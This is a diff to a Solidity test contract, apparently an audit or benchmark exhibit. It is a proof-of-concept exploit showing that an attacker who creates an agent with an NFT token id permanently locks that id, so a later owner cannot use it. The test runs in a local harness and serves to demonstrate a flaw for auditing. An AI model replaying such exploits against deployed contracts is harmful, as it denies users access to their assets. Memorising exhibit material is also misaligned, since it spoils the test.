@@ -1,66 +1,51 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-
-contract SimpleNFT_434_L08_r1 {
-    mapping(uint256 => address) public ownerOf;
-
-    function mint(address to, uint256 id) external {
-        ownerOf[id] = to;
-    }
-
-    function transferFrom(address from, address to, uint256 id) external {
-        require(ownerOf[id] == from, "not owner");
-        require(msg.sender == from, "not authorized");
-        ownerOf[id] = to;
-    }
-}
+import "../MockERC721.sol";
 
 contract Exploit_434_L08_r1 is ExhibitHarness {
+    MockERC721 nft;
+    address alice = address(0xA11CE1);
+    address bob = address(0xB0B);
+
+    bytes4 constant CREATE_AGENT_NFT_SEL =
+        bytes4(keccak256("createAgentWithNFT(bytes32,string,address,string,uint256)"));
+
+    function _setup() private {
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(alice, 123);
+        nft.mint(bob, 456);
+        _attacker(alice);
+        _victim(bob);
+        _protocol(address(blueprint));
+    }
+
+    function _bobCreate(uint256 tokenId, bytes32 pid) private returns (bool) {
+        bytes memory data = abi.encodeWithSelector(
+            CREATE_AGENT_NFT_SEL, pid, "proposal", address(0), "https://server", tokenId
+        );
+        vm.prank(bob);
+        return _probe("bobCreateAgent", address(blueprint), data);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _setup();
 
-        SimpleNFT_434_L08_r1 nft = new SimpleNFT_434_L08_r1();
-        blueprint.setNFTContractAddress(address(nft));
+        // Before: Bob legitimately creates an agent with his fresh NFT 456.
+        bool okBefore = _bobCreate(456, bytes32(uint256(1)));
+        assertTrue(okBefore, "before probe should succeed");
 
-        address alice = address(0xA11CE1);
-        address bob = address(0xB0B);
-        address carol = address(0xCA201);
-
-        nft.mint(alice, 123);
-        nft.mint(carol, 456);
-
-        // Before probe: Carol uses a fresh unused NFT (456) successfully
-        bytes memory dataBefore = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            keccak256("before"), "proposal", address(0), "https://server", uint256(456)
-        );
-        vm.prank(carol);
-        bool okBefore = _probe("nftAgentCreation", address(blueprint), dataBefore);
-        assertTrue(okBefore, "before probe failed");
-
-        // Attack: Alice creates agent with NFT 123, then transfers to Bob, then Carol
+        // Attacker Alice uses NFT 123, locking nftTokenIdMap[123] = Pickup.
         vm.prank(alice);
-        blueprint.createAgentWithNFT(keccak256("alice"), "proposal", address(0), "https://server", 123);
+        blueprint.createAgentWithNFT(bytes32(uint256(2)), "proposal", address(0), "https://server", 123);
 
-        vm.prank(alice);
-        nft.transferFrom(alice, bob, 123);
+        // NFT 123 is transferred to Bob (mint overwrite simulates ownership change).
+        nft.mint(bob, 123);
 
-        // Bob's attempt reverts
-        vm.prank(bob);
-        vm.expectRevert("NFT token id already used");
-        blueprint.createAgentWithNFT(keccak256("bob"), "proposal", address(0), "https://server", 123);
-
-        vm.prank(bob);
-        nft.transferFrom(bob, carol, 123);
-
-        // After probe: Carol (new owner) attempts to use NFT 123, should revert
-        bytes memory dataAfter = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            keccak256("carol"), "proposal", address(0), "https://server", uint256(123)
-        );
-        vm.prank(carol);
-        bool okAfter = _probe("nftAgentCreation", address(blueprint), dataAfter);
-        assertFalse(okAfter, "after probe should revert");
+        // After: Bob (new owner) attempts a fresh agent creation with NFT 123 -> blocked.
+        bool okAfter = _bobCreate(123, bytes32(uint256(3)));
+        assertFalse(okAfter, "after probe should revert (token id permanently locked)");
     }
 }
